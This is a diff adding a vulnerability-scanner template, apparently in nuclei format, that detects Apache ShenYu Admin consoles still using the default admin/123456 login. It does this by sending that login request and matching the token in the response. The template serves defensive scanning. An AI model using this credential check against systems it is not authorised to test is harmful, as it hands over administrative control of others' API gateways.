@@ -1,0 +1,52 @@
+id: apache-shenyu-default-login
+name: Apache ShenYu Admin - Default Login
+author: s4e-io
+severity: high
+description: Apache ShenYu Admin ships with the default credentials admin/123456. An attacker can log in to the gateway administration console and change plugins, selectors, rules and upstream routes of the API gateway.
+tags:
+- apache
+- shenyu
+- default-login
+- vuln
+- nuclei
+references:
+- https://shenyu.apache.org/docs/deployment/deployment-local/
+- https://github.com/apache/shenyu/blob/v2.7.2/shenyu-admin/src/main/resources/sql-script/h2/schema.sql
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- method: GET
+  path:
+  - /
+  redirects: true
+  max-redirects: 2
+- raw:
+  - 'GET /platform/login?userName={{username}}&password={{password}} HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  attack: pitchfork
+  payloads:
+    username:
+    - admin
+    password:
+    - '123456'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains(content_type, "application/json")
+    - contains_all(body, "\"code\":200","\"userName\":\"admin\"","\"token\":\"ey")
+  - type: dsl
+    condition: and
+    dsl:
+    - ((status_code_1 == 200) && contains(body_1, "<title>Apache ShenYu Gateway</title>"))
